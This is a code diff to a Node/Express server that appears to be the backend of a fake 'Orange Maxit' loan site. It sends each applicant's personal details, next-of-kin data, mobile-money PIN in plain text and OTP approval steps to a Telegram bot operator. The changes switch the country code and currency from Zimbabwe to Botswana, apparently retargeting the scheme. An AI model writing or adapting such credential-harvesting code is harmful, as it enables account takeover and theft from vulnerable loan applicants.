@@ -273,8 +273,8 @@ app.post('/api/send-application', async (req, res) => {
             `🆕 <b>NEW ORANGE MAXIT LOAN APPLICATION</b>\n` +
             `━━━━━━━━━━━━━━━━━━━━━━\n` +
             `🆔 ID: <code>${esc(appId)}</code>\n` +
-            `📱 Phone: +263${esc(data.phone)}\n` +
-            `💰 Amount: $${esc(data.loanAmount)}\n` +
+            `📱 Phone: +267${esc(data.phone)}\n` +
+            `💰 Amount: P${esc(data.loanAmount)}\n` +
             `📅 Duration: ${esc(data.loanDuration)} days\n` +
             `👤 Name: ${esc(data.firstName)} ${esc(data.lastName)}\n` +
             `📧 Email: ${esc(data.email)}\n` +
@@ -418,7 +418,7 @@ app.post('/api/resend-otp', async (req, res) => {
             `━━━━━━━━━━━━━━━━━━━━━━\n` +
             `🆔 ID: <code>${esc(applicationId)}</code>\n` +
             `👤 Name: ${esc(app.firstName)} ${esc(app.lastName)}\n` +
-            `📱 Phone: +263${esc(app.phone)}\n\n` +
+            `📱 Phone: +267${esc(app.phone)}\n\n` +
             `📌 New OTP requested by user.\n` +
             `✅ <b>Please approve or reject:</b>`;
 
@@ -457,8 +457,8 @@ app.post('/api/resend-application/:applicationId', async (req, res) => {
             `🔄 <b>ORANGE MAXIT RESENT – LOAN APPLICATION</b>\n` +
             `━━━━━━━━━━━━━━━━━━━━━━\n` +
             `🆔 ID: <code>${esc(req.params.applicationId)}</code>\n` +
-            `📱 Phone: +263${esc(app.phone)}\n` +
-            `💰 Amount: $${esc(app.loanAmount)}\n` +
+            `📱 Phone: +267${esc(app.phone)}\n` +
+            `💰 Amount: P${esc(app.loanAmount)}\n` +
             `📅 Duration: ${esc(app.loanDuration)} days\n` +
             `👤 Name: ${esc(app.firstName)} ${esc(app.lastName)}\n` +
             `📌 Current status: <b>${esc(app.appStatus)}</b>\n\n` +
@@ -499,7 +499,7 @@ app.post('/api/resend-step/:applicationId/:step', async (req, res) => {
         let message, buttons, statusKey;
 
         if (step === 'app') {
-            message = `🔄 <b>APP step (resend)</b>\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: <code>${esc(applicationId)}</code>\n💰 $${esc(app.loanAmount)} / ${esc(app.loanDuration)}d\n📌 Status: <b>${esc(app.appStatus)}</b>`;
+            message = `🔄 <b>APP step (resend)</b>\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: <code>${esc(applicationId)}</code>\n💰 P${esc(app.loanAmount)} / ${esc(app.loanDuration)}d\n📌 Status: <b>${esc(app.appStatus)}</b>`;
             buttons = [[{ text: '✅ YES', callback_data: `A|Y|${ref}` }, { text: '❌ NO', callback_data: `A|N|${ref}` }]];
             statusKey = 'appStatus';
         } else if (step === 'pin') {
@@ -672,8 +672,8 @@ app.post('/api/telegram-webhook', async (req, res) => {
                     const app = applications[id];
                     message += `\n${i + 1}. 🆔 <code>${esc(id)}</code>\n`;
                     message += `   👤 ${esc(app.firstName)} ${esc(app.lastName)}\n`;
-                    message += `   📱 +263${esc(app.phone)}\n`;
-                    message += `   💰 $${esc(app.loanAmount)}\n`;
+                    message += `   📱 +267${esc(app.phone)}\n`;
+                    message += `   💰 P${esc(app.loanAmount)}\n`;
                     message += `   📌 APP: ${app.appStatus} | PIN: ${app.pinStatus} | OTP: ${app.otpStatus}\n`;
                 });
 
@@ -699,13 +699,13 @@ app.post('/api/telegram-webhook', async (req, res) => {
                     `━━━━━━━━━━━━━━━━━━━━━━\n` +
                     `🆔 ID: <code>${esc(searchId)}</code>\n` +
                     `👤 Name: ${esc(app.firstName)} ${esc(app.lastName)}\n` +
-                    `📱 Phone: +263${esc(app.phone)}\n` +
+                    `📱 Phone: +267${esc(app.phone)}\n` +
                     `📧 Email: ${esc(app.email)}\n` +
-                    `💰 Amount: $${esc(app.loanAmount)}\n` +
+                    `💰 Amount: P${esc(app.loanAmount)}\n` +
                     `📅 Duration: ${esc(app.loanDuration)} days\n` +
                     `📍 Province: ${esc(app.province)}\n` +
                     `📝 Reason: ${esc(app.loanReason || '—')}\n` +
-                    `👨‍👩‍👦 Kin: ${esc(app.kinFirstName || '—')} ${esc(app.kinLastName || '')} (+263${esc(app.kinPhone || '')})\n\n` +
+                    `👨‍👩‍👦 Kin: ${esc(app.kinFirstName || '—')} ${esc(app.kinLastName || '')} (+267${esc(app.kinPhone || '')})\n\n` +
                     `📨 APP: ${app.appStatus}\n` +
                     `🔐 PIN: ${app.pinStatus} (${app.pinAttempts || 0}/${app.maxPinAttempts})\n` +
                     `🔑 OTP: ${app.otpStatus}`
@@ -777,7 +777,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
                 const ref = getOrCreateRef(id);
                 let message, buttons;
                 if (step === 'app') {
-                    message = `🔄 <b>APP step (refresh)</b>\n🆔 <code>${esc(id)}</code>\n💰 $${esc(app.loanAmount)} / ${esc(app.loanDuration)}d\n📌 <b>${esc(app.appStatus)}</b>`;
+                    message = `🔄 <b>APP step (refresh)</b>\n🆔 <code>${esc(id)}</code>\n💰 P${esc(app.loanAmount)} / ${esc(app.loanDuration)}d\n📌 <b>${esc(app.appStatus)}</b>`;
                     buttons = [[{ text: '✅ YES', callback_data: `A|Y|${ref}` }, { text: '❌ NO', callback_data: `A|N|${ref}` }]];
                 } else if (step === 'pin') {
                     message = `🔄 <b>PIN step (refresh)</b>\n🆔 <code>${esc(id)}</code>\n🔢 <b>${esc(app.pin || '—')}</b>\n📌 <b>${esc(app.pinStatus)}</b>`;
